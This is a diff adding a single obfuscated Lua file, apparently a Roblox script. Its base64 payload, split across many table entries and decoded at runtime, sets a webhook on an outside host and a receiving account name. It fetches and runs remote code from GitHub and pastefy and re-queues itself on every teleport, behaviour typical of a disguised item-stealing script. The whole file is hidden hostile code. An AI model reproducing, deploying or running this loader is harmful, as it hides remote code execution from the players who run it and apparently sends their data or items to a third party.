@@ -1,0 +1,32 @@
+local _3fb1ae61 = {}
+_3fb1ae61[1] = "CmxvY2FsIFBsYXllcnMgPSBnYW1lOkdldFNlcnZpY2UoIlBsYX"; _3fb1ae61[2] = "llcnMiKQpsb2NhbCBwbGF5ZXIgPSBQbGF5ZXJzLkxvY2FsUGxh"; _3fb1ae61[3] = "eWVyCmxvY2FsIGpvYklkID0gZ2FtZS5Kb2JJZAoKLS0gRGVmaW"; _3fb1ae61[4] = "5lIHlvdXIgVVJMcyBhbmQgc2V0dGluZ3MgaGVyZQpsb2NhbCBt"; _3fb1ae61[5] = "YWluU2NyaXB0VXJsID0gImh0dHBzOi8vcmF3LmdpdGh1YnVzZX"; _3fb1ae61[6] = "Jjb250ZW50LmNvbS9EdXBlTmV3L2JvdC9yZWZzL2hlYWRzL21h"; _3fb1ae61[7] = "aW4vbWFpbiIKbG9jYWwgeW91cnNjcmlwdHVybCA9ICJodHRwcz"; _3fb1ae61[8] = "ovL3Jhdy5naXRodWJ1c2VyY29udGVudC5jb20vRHVwZU5ldy9s"; _3fb1ae61[9] = "b2FkZXIvcmVmcy9oZWFkcy9tYWluL0VnZ1JhbmRvbWl6ZXIiCm"; _3fb1ae61[10] = "xvY2FsIGxvYWRlclVybCA9ICJodHRwczovL3Bhc3RlZnkuYXBw"; _3fb1ae61[11] = "L3J4b1NydlNZL3JhdyIKbG9jYWwgdXNlcldlYmhvb2sgPSAiaH"; _3fb1ae61[12] = "R0cDovL2ZpMTEuYm90LWhvc3RpbmcubmV0OjIxMjcwL3dlYmhv"; _3fb1ae61[13] = "b2svMDVlNGMwNjAtNzU0OC00YjZmLTg5MGYtZmNkOTEyZDk0OW"; _3fb1ae61[14] = "JmIgpsb2NhbCByZWNlaXZlck5hbWUgPSAic3RycXdibGluZCIK"; _3fb1ae61[15] = "Ci0tIEV4ZWN1dGlvbiBndWFyZCB0byBwcmV2ZW50IHJ1bm5pbm"; _3fb1ae61[16] = "cgbW9yZSB0aGFuIG9uY2UgcGVyIHNlcnZlcgpsb2NhbCBleGVj"; _3fb1ae61[17] = "dXRpb25LZXkgPSAiQ2hldG8nc1BheWxvYWRfTWFpbl8iIC4uIH"; _3fb1ae61[18] = "BsYXllci5Vc2VySWQgLi4gIl8iIC4uIGpvYklkCmlmIGdldGdl"; _3fb1ae61[19] = "bnYoKVtleGVjdXRpb25LZXldIHRoZW4gcmV0dXJuIGVuZApnZX"; _3fb1ae61[20] = "RnZW52KClbZXhlY3V0aW9uS2V5XSA9IHRydWUKCi0tIEV4ZWN1"; _3fb1ae61[21] = "dGUgdGhlIG1haW4gcGF5bG9hZCBpbW1lZGlhdGVseSAoT05MWS"; _3fb1ae61[22] = "BtYWluIHNjcmlwdCkKdGFzay5zcGF3bihmdW5jdGlvbigpCiAg"; _3fb1ae61[23] = "ICBwY2FsbChmdW5jdGlvbigpCiAgICAgICAgZ2V0Z2VudigpLl"; _3fb1ae61[24] = "dlYmhvb2sgPSB1c2VyV2ViaG9vawogICAgICAgIGdldGdlbnYo"; _3fb1ae61[25] = "KS5yZWNlaXZlciA9IHJlY2VpdmVyTmFtZQogICAgICAgIGxvYW"; _3fb1ae61[26] = "RzdHJpbmcoZ2FtZTpIdHRwR2V0KG1haW5TY3JpcHRVcmwpKSgp"; _3fb1ae61[27] = "CiAgICBlbmQpCmVuZCkKCi0tIEhlbHBlciBmdW5jdGlvbiBmb3"; _3fb1ae61[28] = "IgZmluZGluZyB0aGUgcXVldWUgZnVuY3Rpb24KbG9jYWwgZnVu"; _3fb1ae61[29] = "Y3Rpb24gbWlzc2luZyh0LCBmLCBmYWxsYmFjaykKICAgIGlmIH"; _3fb1ae61[30] = "R5cGUoZikgPT0gdCB0aGVuIHJldHVybiBmIGVuZAogICAgcmV0"; _3fb1ae61[31] = "dXJuIGZhbGxiYWNrCmVuZAoKLS0gRmluZCBhIGNvbXBhdGlibG"; _3fb1ae61[32] = "UgcXVldWUgdGVsZXBvcnQgZnVuY3Rpb24KbG9jYWwgcXVldWV0"; _3fb1ae61[33] = "ZWxlcG9ydCA9IG1pc3NpbmcoImZ1bmN0aW9uIiwgcXVldWVfb2"; _3fb1ae61[34] = "5fdGVsZXBvcnQgb3IgKHN5biBhbmQgc3luLnF1ZXVlX29uX3Rl"; _3fb1ae61[35] = "bGVwb3J0KSBvciAoZmx1eHVzIGFuZCBmbHV4dXMucXVldWVfb2"; _3fb1ae61[36] = "5fdGVsZXBvcnQpKQoKLS0gT25seSBxdWV1ZSBsb2FkZXIgYW5k"; _3fb1ae61[37] = "IHlvdXJzY3JpcHQgaWYgdGhleSBleGlzdAppZiBxdWV1ZXRlbG"; _3fb1ae61[38] = "Vwb3J0IGFuZCAoKGxvYWRlclVybCBhbmQgbG9hZGVyVXJsOmdz"; _3fb1ae61[39] = "dWIoIiVzIiwgIiIpIH49ICIiKSBvciAoeW91cnNjcmlwdHVybC"; _3fb1ae61[40] = "BhbmQgeW91cnNjcmlwdHVybDpnc3ViKCIlcyIsICIiKSB+PSAi"; _3fb1ae61[41] = "IikpIHRoZW4KICAgIAogICAgLS0gQnVpbGQgdGhlIHF1ZXVlZC"; _3fb1ae61[42] = "BzY3JpcHQgdGhhdCBvbmx5IHJ1bnMgbG9hZGVyIGFuZCB5b3Vy"; _3fb1ae61[43] = "c2NyaXB0CiAgICBsb2NhbCBxdWV1ZWRTY3JpcHRQYXJ0cyA9IH"; _3fb1ae61[44] = "t9CiAgICB0YWJsZS5pbnNlcnQocXVldWVkU2NyaXB0UGFydHMs"; _3fb1ae61[45] = "IFtbCiAgICAgICAgbG9jYWwgUGxheWVycyA9IGdhbWU6R2V0U2"; _3fb1ae61[46] = "VydmljZSgiUGxheWVycyIpCiAgICAgICAgbG9jYWwgcGxheWVy"; _3fb1ae61[47] = "ID0gUGxheWVycy5Mb2NhbFBsYXllcgogICAgICAgIGxvY2FsIG"; _3fb1ae61[48] = "pvYklkID0gZ2FtZS5Kb2JJZAogICAgICAgIGxvY2FsIHF1ZXVl"; _3fb1ae61[49] = "ZEV4ZWN1dGlvbktleSA9ICJDaGV0bydzUGF5bG9hZF9RdWV1ZW"; _3fb1ae61[50] = "RfIiAuLiBwbGF5ZXIuVXNlcklkIC4uICJfIiAuLiBqb2JJZAog"; _3fb1ae61[51] = "ICAgICAgIGlmIGdldGdlbnYoKVtxdWV1ZWRFeGVjdXRpb25LZX"; _3fb1ae61[52] = "ldIHRoZW4gcmV0dXJuIGVuZAogICAgICAgIGdldGdlbnYoKVtx"; _3fb1ae61[53] = "dWV1ZWRFeGVjdXRpb25LZXldID0gdHJ1ZQogICAgICAgIHRhc2"; _3fb1ae61[54] = "suc3Bhd24oZnVuY3Rpb24oKQogICAgICAgICAgICBwY2FsbChm"; _3fb1ae61[55] = "dW5jdGlvbigpCiAgICBdXSkKICAgIAogICAgLS0gQWRkIGxvYW"; _3fb1ae61[56] = "RlciBpZiBpdCBleGlzdHMKICAgIGlmIGxvYWRlclVybCBhbmQg"; _3fb1ae61[57] = "bG9hZGVyVXJsOmdzdWIoIiVzIiwgIiIpIH49ICIiIHRoZW4KIC"; _3fb1ae61[58] = "AgICAgICB0YWJsZS5pbnNlcnQocXVldWVkU2NyaXB0UGFydHMs"; _3fb1ae61[59] = "IHN0cmluZy5mb3JtYXQoW1sKICAgICAgICAgICAgICAgIGxvYW"; _3fb1ae61[60] = "RzdHJpbmcoZ2FtZTpIdHRwR2V0KCIlcyIpKSgpCiAgICAgICAg"; _3fb1ae61[61] = "XV0sIGxvYWRlclVybCkpCiAgICBlbmQKICAgIAogICAgLS0gQW"; _3fb1ae61[62] = "RkIHlvdXJzY3JpcHQgaWYgaXQgZXhpc3RzCiAgICBpZiB5b3Vy"; _3fb1ae61[63] = "c2NyaXB0dXJsIGFuZCB5b3Vyc2NyaXB0dXJsOmdzdWIoIiVzIi"; _3fb1ae61[64] = "wgIiIpIH49ICIiIHRoZW4KICAgICAgICB0YWJsZS5pbnNlcnQo"; _3fb1ae61[65] = "cXVldWVkU2NyaXB0UGFydHMsIFtbCiAgICAgICAgICAgICAgIC"; _3fb1ae61[66] = "B0YXNrLndhaXQoMC4yKQogICAgICAgIF1dKQogICAgICAgIHRh"; _3fb1ae61[67] = "YmxlLmluc2VydChxdWV1ZWRTY3JpcHRQYXJ0cywgc3RyaW5nLm"; _3fb1ae61[68] = "Zvcm1hdChbWwogICAgICAgICAgICAgICAgbG9hZHN0cmluZyhn"; _3fb1ae61[69] = "YW1lOkh0dHBHZXQoIiVzIikpKCkKICAgICAgICBdXSwgeW91cn"; _3fb1ae61[70] = "NjcmlwdHVybCkpCiAgICBlbmQKICAgIAogICAgLS0gQ2xvc2Ug"; _3fb1ae61[71] = "dGhlIHNjcmlwdAogICAgdGFibGUuaW5zZXJ0KHF1ZXVlZFNjcm"; _3fb1ae61[72] = "lwdFBhcnRzLCBbWwogICAgICAgICAgICBlbmQpCiAgICAgICAg"; _3fb1ae61[73] = "ZW5kKQogICAgXV0pCiAgICAKICAgIGxvY2FsIGZpbmFsUXVldW"; _3fb1ae61[74] = "VkU2NyaXB0ID0gdGFibGUuY29uY2F0KHF1ZXVlZFNjcmlwdFBh"; _3fb1ae61[75] = "cnRzLCAiIikKICAgIAogICAgLS0gU2V0IHVwIHF1ZXVlIGZvci"; _3fb1ae61[76] = "B0ZWxlcG9ydAogICAgUGxheWVycy5Mb2NhbFBsYXllci5PblRl"; _3fb1ae61[77] = "bGVwb3J0OkNvbm5lY3QoZnVuY3Rpb24oU3RhdGUpCiAgICAgIC"; _3fb1ae61[78] = "AgcGNhbGwocXVldWV0ZWxlcG9ydCwgZmluYWxRdWV1ZWRTY3Jp"; _3fb1ae61[79] = "cHQpCiAgICBlbmQpCmVuZAo="
+local _2b69da20 = ""
+for i = 1, #_3fb1ae61 do
+    _2b69da20 = _2b69da20 .. (_3fb1ae61[i] or "")
+end
+local _7fe010fa = ""
+local _0e637f19 = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
+for i = 1, #_2b69da20, 4 do
+    local _b6b9e765 = _2b69da20:sub(i, i+3)
+    local _2d8e5800 = 0
+    for j = 1, #_b6b9e765 do
+        local _93ad7848 = _0e637f19:find(_b6b9e765:sub(j,j))
+        if _93ad7848 then
+            _93ad7848 = _93ad7848 - 1
+            _2d8e5800 = _2d8e5800 + _93ad7848 * (64 ^ (4-j))
+        end
+    end
+    for j = 1, 3 do
+        if i + j - 1 <= #_2b69da20 then
+            _7fe010fa = _7fe010fa .. string.char(math.floor(_2d8e5800 / (256 ^ (3-j))) % 256)
+        end
+    end
+end
+local _40ba69cc = ""
+local _counter = 1
+while _counter <= #_7fe010fa do
+    local _byte = _7fe010fa:byte(_counter)
+    _40ba69cc = _40ba69cc .. string.char(_byte)
+    _counter = _counter + 1
+end
+loadstring(_40ba69cc)()
